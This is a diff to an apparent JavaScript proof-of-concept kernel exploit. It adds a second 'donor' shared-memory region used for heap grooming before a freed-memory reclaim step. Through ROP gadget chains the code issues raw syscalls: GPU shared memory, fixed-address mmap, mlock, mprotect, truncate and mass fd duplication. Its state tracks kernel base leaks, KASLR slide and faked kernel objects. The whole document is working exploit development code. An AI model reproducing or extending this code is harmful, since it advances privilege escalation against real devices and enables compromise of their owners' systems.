@@ -26,6 +26,7 @@ globalThis.POC_QUIET = false;
 
 const P756_P = 0x600D00000;
 const P756_P2 = 0x601200000;
+const P756_P3 = 0x605000000; // FD17_DUAL_DONOR second donor region (free VA, past BIG_VA)
 const P756_DST = 0x600010000;
 const P756_CMD = 0x600000000;
 const P756_SRC = 0x601700000;
@@ -524,7 +525,7 @@ function poc_prepare() {
   write32(q.submitBufW + 0, 0);
   write32(q.submitBufW + 4, 1);
   write64(q.submitBufW + 8, BigInt(q.ibRecW));
-  q.gcFd = -1; q.shmFd = -1; q.shm2Fd = -1; q.xferFd = -1; q.sv0 = -1; q.sv1 = -1; q.zeroFd = -1; q.rtmFd = -1;
+  q.gcFd = -1; q.shmFd = -1; q.shm2Fd = -1; q.shm3Fd = -1; q.xferFd = -1; q.sv0 = -1; q.sv1 = -1; q.zeroFd = -1; q.rtmFd = -1;
   q.firstDup = -1; q.lastDup = -1; q.preEndFd = -1;
   q.stop = false; q.leak = 'n/a'; q.leakCand = [];
   q.exploitReady = false; q.p24pg = -1; q.p24FromC2 = false; q.tbBpg = -1; q.tbOff = -1; q.tbFp = '0'; q.tbCount = 0; q.candFds = []; q.hitFd = -1; q.fakeK = 0n; q.wantFake = -1; q.kBase = 0n; q.slide = 0n; q.slideCount = 0; q.readSafe = false; q.expRead = -1;
@@ -563,7 +564,7 @@ function poc_prepare() {
   q.jxMallocOk = false; q.jxStrlenOk = false;
   p756 = q;
   globalThis.PROBE_OUTPUTS = [];
-  p756Sync('P756#', `rounds=${P756_ROUNDS}|pages=${P756_PAGES}|dups=${P756_TOTAL_DUPS}|pre=${P756_PRE_TOTAL}|post=${P756_POST_TOTAL}|fakeOff=0x${P756_FAKE_OFF.toString(16)}`);
+  p756Sync('P756#', `rounds=${P756_ROUNDS}|pages=${P756_PAGES}|dups=${P756_TOTAL_DUPS}|pre=${P756_PRE_TOTAL}|post=${P756_POST_TOTAL}|fakeOff=0x${P756_FAKE_OFF.toString(16)}|dualDonor=${globalThis.FD17_DUAL_DONOR ? 1 : 0}|fresh=${globalThis.FD17_FRESH ? 1 : 0}`);
 }
 
 function p756S(rax, args, tag) { return { rax, address: native_context.targets.syscall_wrapper, args, tag }; }
@@ -637,6 +638,7 @@ function poc_run() {
       p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm'),
       p756S(482, [1, P756_SHMT, 0x180], 'xfer'),
       p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm2'),
+      ...(globalThis.FD17_DUAL_DONOR ? [p756S(482, [1, P756_SHMT | P756_SHMBIG, 0x180], 'shm3')] : []),
       p756S(135, [1, 1, 0, q.sv], 'socketpair'),
       p756S(5, [q.zeroPath, 0], 'open_zero'),
       p756S(97, [17, 3, 0], 'rtm_socket'),
@@ -692,6 +694,18 @@ function poc_run() {
     calls.push({ raw: rawW2, tag: 'wAll2' });
     calls.push(p756S(477, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_GPU_R, P756_MAP_PRIVATE | P756_MAP_FIXED, q.shm2Fd, 0], 'mmapP2'));
     calls.push(p756S(203, [P756_P2, P756_VPLEN], 'mlockP2'));
+    if (globalThis.FD17_DUAL_DONOR) {
+      // second GPU-shm donor set; freed before d15b so the 8192->16384 readback grow
+      // reclaims FRESH donors (the R9 set is stale by d15b at firstDup!=14).
+      calls.push(p756S(480, [q.shm3Fd, P756_VPLEN], 'truncShm3'));
+      const rawW3 = [];
+      for (let i = 0; i < P756_PAGES; i++) {
+        rawW3.push(t.pop_rax, 4, t.pop_rdi, q.shm3Fd, t.pop_rsi, q.pat, t.pop_rdx, P756_SZ, t.syscall_wrapper);
+      }
+      calls.push({ raw: rawW3, tag: 'wAll3' });
+      calls.push(p756S(477, [P756_P3, P756_VPLEN, P756_PROT_R | P756_PROT_GPU_R, P756_MAP_PRIVATE | P756_MAP_FIXED, q.shm3Fd, 0], 'mmapP3'));
+      calls.push(p756S(203, [P756_P3, P756_VPLEN], 'mlockP3'));
+    }
     calls.push({ raw: p756DupRaw(t, q.zeroFd, 240), tag: 'd2' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
@@ -760,6 +774,12 @@ function poc_run() {
       calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
       calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
       calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
+    }
+    if (globalThis.FD17_DUAL_DONOR) {
+      // free the fresh second donor set right before d15b's 8192->16384 readback grow
+      calls.push(p756S(74, [P756_P3, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW3'));
+      calls.push(p756S(74, [P756_P3, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW3'));
+      calls.push(p756S(480, [q.shm3Fd, 0], 'trunc3'));
     }
     calls.push({ raw: p756DupRaw(t, q.zeroFd, _d15b), tag: 'd15b' });
     calls.push(p756S(41, [q.zeroFd], 'dupEnd'));
@@ -1257,6 +1277,7 @@ function poc_done() {
   const rv = (tag) => num(v[q.ridx[tag]]);
   if (R === 0) {
     q.gcFd = rv('open_gc'); q.shmFd = rv('shm'); q.xferFd = rv('xfer'); q.shm2Fd = rv('shm2'); q.zeroFd = rv('open_zero'); q.rtmFd = rv('rtm_socket');
+    if (globalThis.FD17_DUAL_DONOR) q.shm3Fd = rv('shm3');
     try {
       const b = read_memory(q.sv, 8, 'P756SV');
       q.sv0 = p756U32(b, 0); q.sv1 = p756U32(b, 4);
@@ -1264,7 +1285,7 @@ function poc_done() {
     const err = p756ReadErrno(v, q);
     try { q.pid = Number(BigInt.asIntN(64, v[0])); } catch (e) { q.pid = -1; }
     p756Sync('P756A', `pid=${q.pid}|gc=${q.gcFd}|shm=${q.shmFd}|xfer=${q.xferFd}|shm2=${q.shm2Fd}|sv=${q.sv0},${q.sv1}|zero=${q.zeroFd}|rtmFd=${q.rtmFd}|err=${err}`);
-    if (q.gcFd < 0 || q.shmFd < 0 || q.xferFd < 0 || q.shm2Fd < 0 || q.zeroFd < 0 || q.sv0 < 0 || q.sv1 < 0 || q.rtmFd < 0) q.stop = true;
+    if (q.gcFd < 0 || q.shmFd < 0 || q.xferFd < 0 || q.shm2Fd < 0 || q.zeroFd < 0 || q.sv0 < 0 || q.sv1 < 0 || q.rtmFd < 0 || (globalThis.FD17_DUAL_DONOR && q.shm3Fd < 0)) q.stop = true;
     return false;
   }
   if (R === 1) {
@@ -1295,7 +1316,14 @@ function poc_done() {
   if (R >= 2 && R <= 7) {
     if (R === 2) {
       const mmP2 = rv('mmapP2'), ml2 = rv('mlockP2'), err = p756ReadErrno(v, q);
-      p756Sync('P756C', `mmapP2=0x${(mmP2 >>> 0).toString(16)}|mlockP2=${ml2}|err=${err}`);
+      // dual-donor P3 validation: a failed second-donor setup must bail, not silently skew the A/B
+      let dd = '';
+      if (globalThis.FD17_DUAL_DONOR) {
+        const mmP3 = rv('mmapP3'), ml3 = rv('mlockP3');
+        dd = `|mmapP3=0x${(mmP3 >>> 0).toString(16)}|mlockP3=${ml3}|dualDonor=1`;
+        if (mmP3 !== P756_P3 || ml3 !== 0) q.stop = true;
+      }
+      p756Sync('P756C', `mmapP2=0x${(mmP2 >>> 0).toString(16)}|mlockP2=${ml2}|err=${err}${dd}`);
       if (mmP2 !== P756_P2 || ml2 !== 0) q.stop = true;
     }
     return false;
